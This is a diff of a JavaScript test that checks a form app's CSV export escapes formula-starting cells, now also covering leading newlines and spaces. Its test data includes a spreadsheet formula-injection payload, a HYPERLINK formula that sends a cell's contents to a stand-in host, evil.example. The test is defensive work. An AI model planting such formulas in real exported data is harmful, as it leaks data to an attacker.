@@ -93,11 +93,12 @@ test('a plain form post leads only to pages of the site', async () => {
 });
 
 test('the CSV of submissions turns no cell into a formula', () => {
-  const text = csv([['Eingegangen', 'Name', 'Nachricht'], ['2026-06-01T10:00:00.000Z', '=HYPERLINK("https://evil.example/?"&A2,"Details")', '+49 30 123'], ['x', '-1', '@SUM(A1)'], ['x', '\tTab', '\rReturn'], ['x', 'a=b', 'Ä "Zitat"']]);
+  const text = csv([['Eingegangen', 'Name', 'Nachricht'], ['2026-06-01T10:00:00.000Z', '=HYPERLINK("https://evil.example/?"&A2,"Details")', '+49 30 123'], ['x', '-1', '@SUM(A1)'], ['\nLine', '\tTab', '\rReturn'], [' =x', ' +x', ' -x', ' @x'], ['x', 'a=b', 'Ä "Zitat"']]);
   assert.equal(text, '﻿"Eingegangen";"Name";"Nachricht"\r\n'
     + '"2026-06-01T10:00:00.000Z";"\'=HYPERLINK(""https://evil.example/?""&A2,""Details"")";"\'+49 30 123"\r\n'
     + '"x";"\'-1";"\'@SUM(A1)"\r\n'
-    + '"x";"\'\tTab";"\'\rReturn"\r\n'
+    + '"\'\nLine";"\'\tTab";"\'\rReturn"\r\n'
+    + '"\' =x";"\' +x";"\' -x";"\' @x"\r\n'
     + '"x";"a=b";"Ä ""Zitat"""\r\n');
 });
 
